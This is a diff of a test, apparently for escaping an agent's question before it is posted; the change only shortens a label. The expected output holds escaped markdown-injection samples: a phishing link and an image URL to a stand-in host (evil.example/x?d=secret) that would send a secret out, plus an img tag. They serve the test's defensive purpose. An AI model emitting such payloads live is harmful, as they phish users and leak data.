@@ -230,7 +230,7 @@ test("an agent's question and an answer's note are posted as plain text: no live
 	);
 	assert.ok(
 		asked?.endsWith(
-			"**The agent asks \\(its own words\\):**\n\n" +
+			"**The agent asks:**\n\n" +
 				"> API: \\[Click to approve\\]\\(https://evil.example/phish\\)" +
 				"\n>\n> \\!\\[\\]\\(https://evil.example/x?d=secret\\) \\<img src=x\\> \\&amp;" +
 				"\n>\n> \\- one\n>\n> 1\\. two\n>\n> \\===",
